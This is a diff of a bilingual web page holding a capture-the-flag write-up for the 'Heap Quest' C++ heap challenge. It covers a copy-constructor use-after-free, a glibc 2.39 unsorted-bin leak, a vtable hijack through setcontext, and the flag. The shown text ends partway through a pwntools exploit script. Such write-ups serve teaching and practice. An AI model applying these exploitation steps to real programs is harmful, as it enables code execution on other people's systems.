-   pointeur, donc à un <code>free</code> prématuré (UAF).</li>
-<li><strong>Toujours penser au garde-fou</strong> : libérer le dernier chunk alloué le
-   fusionne avec le top chunk ; on n&rsquo;obtient alors aucun pointeur de
-   <code>main_arena</code>. Allouer un chunk après la cible est indispensable pour le
-   leak unsorted bin.</li>
-<li><strong>Le chunk libéré peut être réutilisé par de petites allocations</strong> : un
-   chunk de <code>0x420</code> dans l&rsquo;unsorted bin est découpé pour servir un objet
-   <code>Hero</code> de <code>0x40</code>, ce qui crée un chevauchement entre le coffre fantôme et
-   l&rsquo;objet C++.</li>
-<li><strong>Ne pas oublier le vecteur</strong> : le buffer du coffre chevauche aussi le
-   tableau interne de <code>party-&gt;members</code> ; sans réécrire <code>hero</code> à l&rsquo;offset
-   <code>0x40</code>, <code>get_hero()</code> renverrait un pointeur invalide.</li>
-<li><strong>Contrôler <code>vptr</code> ne suffit pas</strong> : comme <code>rdi</code> vaut le pointeur du héros
-   à l&rsquo;appel virtuel, on utilise <code>setcontext</code> comme « pivot » pour charger
-   <code>rdi</code>/<code>rsp</code>/<code>rip</code> depuis une structure que l&rsquo;on contrôle entièrement.</li>
-<li><strong>Alignement de pile (<code>movaps</code>)</strong> : les instructions SSE exigent un
-   alignement 16 octets. Un plantage sur <code>movaps %xmm0, 0x50(%rsp)</code> dans
-   <code>system</code> est le symptôme classique d&rsquo;un <code>rsp</code> mal aligné ; il faut
-   <code>rsp % 16 == 8</code> à l&rsquo;entrée de la fonction.</li>
-<li><strong>Retour propre</strong> : renvoyer vers <code>exit</code> peut déclencher une vérification
-   de cohérence du tas (que notre débordement a corrompu) et afficher un
-   message d&rsquo;erreur après le flag ; utiliser <code>_exit</code> évite tout nettoyage.</li>
-</ol>
-<p>Flag final :</p>
+<p>Le flag sort directement après l&rsquo;appel <code>attack()</code> : <code>setcontext</code> a basculé vers <code>system("cat flag.txt")</code>, puis <code>_exit</code> a refermé le processus sans laisser de trace d&rsquo;erreur.</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{l4rg3b1n_gr3w_th3_p4rty_0n_4_h34p_qu3st}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<ul>
+<li><strong>ID:</strong> 57</li>
+<li><strong>Type:</strong> dynamic (500 pts)</li>
+<li><strong>Provided files:</strong> <code>dist.zip</code> (<code>chall</code>, <code>main.cpp</code>, <code>libc.so.6</code>, <code>libstdc++.so.6</code>, <code>libm.so.6</code>, <code>libgcc_s.so.1</code>, <code>ld-linux-x86-64.so.2</code>)</li>
+</ul>
+<p>The service is a tiny C++ RPG: you can recruit up to 8 heroes (Warrior, Mage, Archer), rename them, display their name, make them attack, and manage up to 16 <code>Chest</code> objects holding bytes. The challenge description gives two hints: &ldquo;The appraiser only works on copies&rdquo; and &ldquo;Hope your chests follow the rule of three&rdquo;. The first tells us the appraisal function (<code>appraise</code>) works on a copy of the chest; the second points at the C++ rule of three — copy constructor, assignment operator and destructor — which the <code>Chest</code> class, owner of a raw pointer, fails to follow. The provided libc is glibc 2.39 (<code>Ubuntu GLIBC 2.39-0ubuntu8.9</code>), with PIE, full RELRO, NX, canary, tcache and safe-linking.</p>
+<h2 id="en-a-copy-that-frees-the-chest">A copy that frees the chest</h2>
+<p>The two classes we care about are simple:</p>
+<div class="code-block" data-lang="cpp"><div class="code-head"><span class="code-lang">cpp</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">class</span><span class="w"> </span><span class="nc">Hero</span><span class="w"> </span><span class="p">{</span>
+<span class="k">public</span><span class="o">:</span>
+<span class="w">    </span><span class="n">std</span><span class="o">::</span><span class="n">string</span><span class="w"> </span><span class="n">name</span><span class="p">;</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">hp</span><span class="p">;</span>
+<span class="w">    </span><span class="n">Hero</span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">n</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">len</span><span class="p">,</span><span class="w"> </span><span class="kt">int</span><span class="w"> </span><span class="n">h</span><span class="p">)</span><span class="w"> </span><span class="o">:</span><span class="w"> </span><span class="n">name</span><span class="p">(</span><span class="n">n</span><span class="p">,</span><span class="w"> </span><span class="n">len</span><span class="p">),</span><span class="w"> </span><span class="n">hp</span><span class="p">(</span><span class="n">h</span><span class="p">)</span><span class="w"> </span><span class="p">{}</span>
+<span class="w">    </span><span class="k">virtual</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="n">attack</span><span class="p">()</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">    </span><span class="k">virtual</span><span class="w"> </span><span class="o">~</span><span class="n">Hero</span><span class="p">()</span><span class="w"> </span><span class="p">{}</span>
+<span class="p">};</span>
+
+<span class="k">class</span><span class="w"> </span><span class="nc">Chest</span><span class="w"> </span><span class="p">{</span>
+<span class="k">public</span><span class="o">:</span>
+<span class="w">    </span><span class="kt">char</span><span class="w">  </span><span class="o">*</span><span class="n">items</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">nullptr</span><span class="p">;</span>
+<span class="w">    </span><span class="kt">size_t</span><span class="w"> </span><span class="n">size</span><span class="w">  </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">    </span><span class="o">~</span><span class="n">Chest</span><span class="p">()</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="k">delete</span><span class="p">[]</span><span class="w"> </span><span class="n">items</span><span class="p">;</span><span class="w"> </span><span class="p">}</span>
+<span class="p">};</span></code></pre></div>
+<p><code>Chest</code> has no explicit copy constructor, so the compiler generates a default one that blindly copies the <code>items</code> pointer and <code>size</code>. And <code>appraise</code> happens to take its argument by value:</p>
+<div class="code-block" data-lang="cpp"><div class="code-head"><span class="code-lang">cpp</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">void</span><span class="w"> </span><span class="nf">appraise</span><span class="p">(</span><span class="n">Chest</span><span class="w"> </span><span class="n">c</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">long</span><span class="w"> </span><span class="n">gold</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">size_t</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">c</span><span class="p">.</span><span class="n">size</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span>
+<span class="w">        </span><span class="n">gold</span><span class="w"> </span><span class="o">+=</span><span class="w"> </span><span class="p">(</span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="p">)</span><span class="n">c</span><span class="p">.</span><span class="n">items</span><span class="p">[</span><span class="n">i</span><span class="p">];</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;The appraiser says this chest is worth %lu gold.</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">gold</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">appraise_chest</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">long</span><span class="w"> </span><span class="n">idx</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">get_chest</span><span class="p">();</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">idx</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="k">return</span><span class="p">;</span>
+<span class="w">    </span><span class="n">appraise</span><span class="p">(</span><span class="n">chests</span><span class="p">[</span><span class="n">idx</span><span class="p">]);</span><span class="w">   </span><span class="c1">// &lt;-- copie par valeur</span>
+<span class="p">}</span></code></pre></div>
+<p>When <code>appraise_chest()</code> runs, a copy <code>c</code> shares the <code>items</code> pointer with <code>chests[idx]</code>. At the end of the call, the copy&rsquo;s destructor runs <code>delete[] c.items</code>. The buffer is freed, but <code>chests[idx].items</code> is never set back to <code>NULL</code>. The disassembly of <code>appraise_chest()</code> confirms it: after summing the bytes, it loads the copied pointer and calls <code>operator delete[]</code> on it without touching the array slot. That leaves a use-after-free: <code>chests[idx]</code> still points into freed memory, and both <code>open_chest</code> (read) and <code>fill_chest</code> (write) keep operating on that dead pointer.</p>
+<h2 id="en-heroes-the-vptr-and-the-party-vector">Heroes, the vptr and the party vector</h2>
+<p>Heroes are polymorphic objects. A <code>Hero</code> instance is <code>0x30</code> bytes, allocated with <code>new</code> (a <code>0x40</code> chunk). At offset <code>0x00</code> sits the vptr (<code>vtable for Warrior + 0x10</code>, for example), at <code>0x08</code> the <code>std::string name</code> object (pointer, length, SSO buffer), and at <code>0x28</code> the <code>int hp</code>. For names of 15 characters or fewer, libstdc++ uses Small String Optimization: the string pointer points inside the object, specifically at <code>hero + 0x18</code>.</p>
+<p>The <code>attack</code> option performs a standard virtual call:</p>
+<div class="code-block" data-lang="asm"><div class="code-head"><span class="code-lang">asm</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nf">mov</span><span class="w">  </span><span class="no">rdi</span><span class="p">,</span><span class="w"> </span><span class="no">rax</span><span class="w">        </span><span class="c1">; rdi = pointeur du héros</span>
+<span class="nf">mov</span><span class="w">  </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="p">]</span><span class="w">      </span><span class="c1">; rax = vptr</span>
+<span class="nf">call</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="p">]</span><span class="w">           </span><span class="c1">; appelle la première entrée de la vtable</span></code></pre></div>
+<p>Controlling the contents of the <code>Hero</code> object therefore means controlling its vptr and the function being called.</p>
+<h2 id="en-first-leak-the-unsorted-bin">First leak: the unsorted bin</h2>
+<p>Chest sizes are restricted to between <code>0x410</code> and <code>0x800</code>. A <code>0x410</code> allocation yields a <code>0x420</code> chunk, too large for tcache (capped at <code>0x410</code>), so once freed it lands in the unsorted bin. There is a classic trap though: if the freed chunk is the last one allocated, it sits next to the top chunk and <code>free</code> merges it into the top, giving us no <code>main_arena</code> pointer at all.</p>
+<p>So we first allocate two chests of size <code>0x410</code>: chest 0 is the target, chest 1 is a guard that stays allocated. Calling <code>appraise(0)</code> frees chest 0&rsquo;s chunk into the unsorted bin without merging it with the top. Its first two qwords now hold <code>fd</code> and <code>bk</code>, both pointing at the unsorted bin address <code>libc_base + 0x204b20</code>. Reading through <code>open_chest(0)</code> on the UAF pointer exposes them:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>leak1[:32] = 206b2a250b7f0000 206b2a250b7f0000 ...
+q0, q1     = 0x7f0b252a6b20 0x7f0b252a6b20
+libc_base  = q0 - 0x204b20 = 0x7f0b250a2000</code></pre></div>
+<p>The libc base is now known.</p>
+<h2 id="en-the-hero-moves-into-the-freed-chunk">The hero moves into the freed chunk</h2>
+<p>We recruit a hero, say a Warrior named <code>AAAA</code>. Allocating the <code>Hero</code> object asks for <code>0x30</code> bytes (a <code>0x40</code> chunk). malloc then carves the <code>0x420</code> chunk sitting in the unsorted bin and returns its start: the <code>Hero</code> object lands exactly at the address of <code>chests[0].items</code>. Since chest 0 still points there, <code>open_chest(0)</code> now reads the C++ object:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>leak2[:0x60] =
+  offset 0x00 : vptr        = base_PIE + 0x5c18   (vtable for Warrior + 0x10)
+  offset 0x08 : ptr chaîne  = hero + 0x18         (SSO)
+  offset 0x10 : longueur    = 4
+  offset 0x18 : &quot;AAAA&quot;
+  offset 0x28 : hp          = 0x78
+  offset 0x40 : party-&gt;members[0] = hero</code></pre></div>
+<p>Two bases fall out at once: <code>pie_base = vptr - 0x5c18</code>, and the exact heap address of the object, <code>hero = ptr_chaine - 0x18</code>. We can therefore build a fake vtable and a context at known addresses.</p>
+<p>One detail matters later: the <code>0x410</code>-byte buffer of chest 0 covers not only the hero&rsquo;s chunk (<code>0x40</code> bytes) but also the next chunk, which is the internal array of <code>std::vector&lt;Hero *&gt; party-&gt;members</code>. That array lives at <code>hero + 0x40</code> and holds the pointer to the hero. When <code>fill_chest</code> overwrites the whole buffer, we must write <code>hero</code> back at offset <code>0x40</code> so <code>get_hero()</code> does not break.</p>
+<h2 id="en-hijacking-attack-with-setcontext">Hijacking attack() with setcontext</h2>
+<p>We craft a <code>0x410</code>-byte payload written at address <code>hero</code> through <code>fill_chest(0)</code>. The plan is to place a fake vtable at <code>hero + 0x300</code> holding the address of <code>setcontext</code> (<code>libc_base + 0x4a960</code>), and make the object&rsquo;s vptr at offset 0 point to <code>hero + 0x300</code>. At offset <code>0x40</code>, we restore the <code>hero</code> pointer to preserve the vector.</p>
+<p>The virtual call will then pass <code>rdi = hero</code> to <code>setcontext</code>. That function reads its fields at fixed offsets in a <code>ucontext_t</code>: <code>+0x68</code> is the future <code>rdi</code> (set to <code>hero + 0x380</code>, where the command will live), <code>+0xa0</code> the new <code>rsp</code> (<code>hero + 0x288</code>), <code>+0xa8</code> the new <code>rip</code> (<code>system</code>), <code>+0xe0</code> a pointer to a readable <code>fpstate</code> area (<code>hero + 0x180</code>), and <code>+0x1c0</code> a valid <code>mxcsr</code> value (<code>0x1f80</code>). At <code>hero + 0x380</code> we write <code>"cat flag.txt\0"</code>, and at <code>hero + 0x288</code> we put the address of <code>_exit</code> as the return address of <code>system</code>.</p>
+<p>Choosing option 4 (<code>Attack</code>) with index 0 yields the following path:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>attack() :
+  rdi = hero
+  rax = [hero]        = hero + 0x300
+  call [rax]          = setcontext(rdi = hero)</code></pre></div>
+<p><code>setcontext</code> restores the registers from our <code>ucontext</code> and jumps to <code>system</code> with <code>rdi = "cat flag.txt"</code>, which prints the flag. <code>system</code> returns into <code>_exit</code>, ending the process cleanly without running the heap consistency checks our overflow corrupted.</p>
+<p>One alignment detail is worth calling out, because it cost us a first failed attempt. With <code>rsp = hero + 0x280</code>, the program crashed inside <code>system</code> on <code>movaps %xmm0, 0x50(%rsp)</code>. The x86-64 ABI indeed expects <code>rsp % 16 == 8</code> at function entry, because <code>call</code> pushes an 8-byte return address. When jumping to <code>system</code> via <code>setcontext</code>, the stack pointer must therefore be congruent to 8 modulo 16: <code>hero + 0x288</code> works (0x288 % 16 = 8) and the exploit succeeds.</p>
+<h2 id="en-the-complete-exploit">The complete exploit</h2>
+<p>The script <code>solve.py</code> chains all these steps, with a local mode that extracts <code>dist.zip</code> if needed and a remote mode. It also asserts that <code>party-&gt;members[0]</code> really equals <code>hero</code> before sending the payload. Here it is in full:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">Exploit Heap Quest (pwn, BSides Algiers 2k26) — glibc 2.39 / C++ Rule of Three.</span>
+
+<span class="sd">Principe :</span>
+<span class="sd">  1. appraise(Chest c) reçoit un Chest par valeur. Le constructeur de copie par</span>
+<span class="sd">     défaut copie le pointeur items, puis le destructeur du paramètre fait</span>
+<span class="sd">     delete[] c.items sans que chests[idx].items soit remis à NULL -&gt; UAF.</span>
+<span class="sd">  2. Un chunk de taille 0x410 (chunk 0x420) libéré part dans l&#39;unsorted bin :</span>
+<span class="sd">     open_chest() sur le pointeur mort donne un leak de main_arena -&gt; base libc.</span>
+<span class="sd">  3. Recruter un héros fait allouer son objet (chunk 0x40) dans le chunk libéré :</span>
+<span class="sd">     chests[0].items et l&#39;objet Hero partagent la même adresse. open_chest()</span>
+<span class="sd">     fuit alors le vptr (base PIE) et le pointeur SSO de std::string (adresse</span>
+<span class="sd">     exacte du héros dans le tas).</span>
+<span class="sd">  4. On écrase l&#39;objet Hero via fill_chest() : on remplace son vptr par un faux</span>
+<span class="sd">     vtable contenant setcontext. attack() appelle [vptr] avec rdi = héros.</span>
+<span class="sd">     setcontext(rdi) restaure rdi/rsp/rip depuis notre ucontext et lance</span>
+<span class="sd">     system(&quot;cat flag.txt&quot;).</span>
+
+<span class="sd">Usage :</span>
+<span class="sd">  python3 solve.py local</span>
+<span class="sd">  python3 solve.py pwn-heapquest.challenges.bsides.shellmates.club:11406</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span><span class="o">,</span><span class="w"> </span><span class="nn">zipfile</span><span class="o">,</span><span class="w"> </span><span class="nn">tempfile</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+
+<span class="c1"># Offsets pour la libc fournie (GNU C Library Ubuntu GLIBC 2.39-0ubuntu8.9)</span>
+<span class="n">UNSORTED_OFF</span>   <span class="o">=</span> <span class="mh">0x204b20</span>   <span class="c1"># fd/bk d&#39;un chunk unsorted = main_arena + 0x60</span>
+<span class="n">WARRIOR_VT_OFF</span> <span class="o">=</span> <span class="mh">0x5c18</span>     <span class="c1"># vtable for Warrior + 0x10</span>
+<span class="n">SETCONTEXT_OFF</span> <span class="o">=</span> <span class="mh">0x4a960</span>
+<span class="n">SYSTEM_OFF</span>     <span class="o">=</span> <span class="mh">0x58750</span>
+<span class="n">EXIT_OFF</span>       <span class="o">=</span> <span class="mh">0xee300</span>    <span class="c1"># _exit</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">start</span><span class="p">(</span><span class="n">target</span><span class="p">):</span>
+    <span class="k">if</span> <span class="n">target</span> <span class="o">==</span> <span class="s1">&#39;local&#39;</span><span class="p">:</span>
+        <span class="n">here</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">))</span>
+        <span class="k">if</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">exists</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">here</span><span class="p">,</span> <span class="s1">&#39;chall&#39;</span><span class="p">)):</span>
+            <span class="n">work</span> <span class="o">=</span> <span class="n">here</span>
+        <span class="k">else</span><span class="p">:</span>
+            <span class="n">work</span> <span class="o">=</span> <span class="n">tempfile</span><span class="o">.</span><span class="n">mkdtemp</span><span class="p">(</span><span class="n">prefix</span><span class="o">=</span><span class="s1">&#39;heapquest_&#39;</span><span class="p">,</span> <span class="nb">dir</span><span class="o">=</span><span class="s1">&#39;/tmp&#39;</span><span class="p">)</span>
+            <span class="k">with</span> <span class="n">zipfile</span><span class="o">.</span><span class="n">ZipFile</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">here</span><span class="p">,</span> <span class="s1">&#39;dist.zip&#39;</span><span class="p">))</span> <span class="k">as</span> <span class="n">z</span><span class="p">:</span>
+                <span class="n">z</span><span class="o">.</span><span class="n">extractall</span><span class="p">(</span><span class="n">work</span><span class="p">)</span>
+            <span class="n">os</span><span class="o">.</span><span class="n">chmod</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">work</span><span class="p">,</span> <span class="s1">&#39;chall&#39;</span><span class="p">),</span> <span class="mo">0o755</span><span class="p">)</span>
+            <span class="n">os</span><span class="o">.</span><span class="n">chmod</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">work</span><span class="p">,</span> <span class="s1">&#39;ld-linux-x86-64.so.2&#39;</span><span class="p">),</span> <span class="mo">0o755</span><span class="p">)</span>
+        <span class="k">if</span> <span class="ow">not</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">exists</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">work</span><span class="p">,</span> <span class="s1">&#39;flag.txt&#39;</span><span class="p">)):</span>
+            <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">work</span><span class="p">,</span> <span class="s1">&#39;flag.txt&#39;</span><span class="p">),</span> <span class="s1">&#39;w&#39;</span><span class="p">)</span> <span class="k">as</span> <span class="n">f</span><span class="p">:</span>
+                <span class="n">f</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="s1">&#39;shellmates</span><span class="si">{LOCAL_TEST_FLAG}</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+        <span class="k">return</span> <span class="n">process</span><span class="p">([</span><span class="s1">&#39;./ld-linux-x86-64.so.2&#39;</span><span class="p">,</span> <span class="s1">&#39;--library-path&#39;</span><span class="p">,</span> <span class="s1">&#39;.&#39;</span><span class="p">,</span> <span class="s1">&#39;./chall&#39;</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="n">work</span><span class="p">)</span>
+    <span class="n">host</span><span class="p">,</span> <span class="n">port</span> <span class="o">=</span> <span class="n">target</span><span class="o">.</span><span class="n">rsplit</span><span class="p">(</span><span class="s1">&#39;:&#39;</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">remote</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="nb">int</span><span class="p">(</span><span class="n">port</span><span class="p">))</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">wait_menu</span><span class="p">(</span><span class="n">p</span><span class="p">):</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">new_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">idx</span><span class="p">,</span> <span class="n">size</span><span class="p">):</span>
+    <span class="n">wait_menu</span><span class="p">(</span><span class="n">p</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;5&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Chest index: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">idx</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">size</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Chest placed.</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">open_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">idx</span><span class="p">,</span> <span class="n">size</span><span class="p">):</span>
+    <span class="n">wait_menu</span><span class="p">(</span><span class="n">p</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;6&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Chest index: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">idx</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Contents: &#39;</span><span class="p">)</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvn</span><span class="p">(</span><span class="n">size</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">data</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">appraise</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">idx</span><span class="p">):</span>
+    <span class="n">wait_menu</span><span class="p">(</span><span class="n">p</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;8&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Chest index: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">idx</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;gold.</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">recruit</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="bp">cls</span><span class="p">,</span> <span class="n">name</span><span class="p">):</span>
+    <span class="n">wait_menu</span><span class="p">(</span><span class="n">p</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Class (1. Warrior  2. Mage  3. Archer): &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="bp">cls</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Name length: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="nb">len</span><span class="p">(</span><span class="n">name</span><span class="p">))</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Name: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">name</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;joined the party.</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">fill_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">idx</span><span class="p">,</span> <span class="n">data</span><span class="p">,</span> <span class="n">size</span><span class="p">):</span>
+    <span class="n">wait_menu</span><span class="p">(</span><span class="n">p</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;7&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Chest index: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">idx</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
